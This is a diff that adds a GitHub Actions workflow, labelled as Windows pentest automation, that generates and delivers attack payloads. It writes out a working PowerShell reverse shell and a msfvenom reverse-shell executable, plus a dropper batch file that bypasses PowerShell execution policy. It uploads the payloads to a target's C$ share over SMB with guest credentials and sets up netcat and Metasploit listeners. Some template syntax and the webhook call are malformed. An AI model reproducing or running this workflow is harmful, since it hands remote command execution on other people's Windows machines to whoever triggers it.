@@ -1,0 +1,72 @@
+# .github/workflows/windows-pivot.yml
+name: Windows Pentest Automation
+on:
+  workflow_dispatch:
+    inputs:
+      target_ip:
+        description: 'Target Windows IP'
+        required: true
+      lhost:
+        description: 'Your IP'
+        required: true
+        default: 'SEU_IP'
+
+jobs:
+  generate-payloads:
+    runs-on: ubuntu-latest
+    steps:
+    - uses: actions/checkout@v4
+    
+    - name: Generate Windows Payloads
+      id: payloads
+      run: |
+        # PowerShell Reverse Shell
+        cat > revshell.ps1 << 'EOF'
+        $client = New-Object System.Net.Sockets.TCPClient('{{ inputs.lhost }}',4444);
+        $stream = $client.GetStream();
+        [byte[]]$bytes = 0..65535|%{0};
+        while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){
+        $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);
+        $sendback = (iex $data 2>&1 | Out-String );
+        $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback);
+        $stream.Write($sendbyte,0,$sendbyte.Length);
+        $stream.Flush()};
+        $client.Close()
+        EOF
+        
+        # EXE payload
+        msfvenom -p windows/shell_reverse_tcp LHOST={{ inputs.lhost }} LPORT=4444 -f exe > shell.exe
+        
+        # Bat dropper
+        echo powershell -ep bypass -f revshell.ps1 -ExecutionPolicy Bypass > dropper.bat
+        
+        # ZIP everything
+        zip payloads.zip revshell.ps1 shell.exe dropper.bat
+        
+    - name: Upload Payloads
+      uses: actions/upload-artifact@v4
+      with:
+        name: windows-payloads-${{ github.run_id }}
+        path: payloads.zip
+
+  deploy:
+    needs: generate-payloads
+    runs-on: ubuntu-latest
+    steps:
+    - name: SMB Delivery (se SMB aberto)
+      run: |
+        smbclient //${{ inputs.target_ip }}/C$ -U guest% -c 'put payloads.zip'
+        
+    - name: HTTP Server
+      run: |
+        python3 -m http.server 8080 &
+        sleep 2
+        curl -X POST discord_webhook "Payloads ready: https://github.com/.../actions/runs/${{ github.run_id }}"
+
+  listener:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Start Listeners
+      run: |
+        echo "nc -lvnp 4444" > listener.sh
+        echo "msfconsole -q -x 'use exploit/multi/handler; set LHOST ${{ inputs.lhost }}; set LPORT 4444; exploit'" >> listener.sh
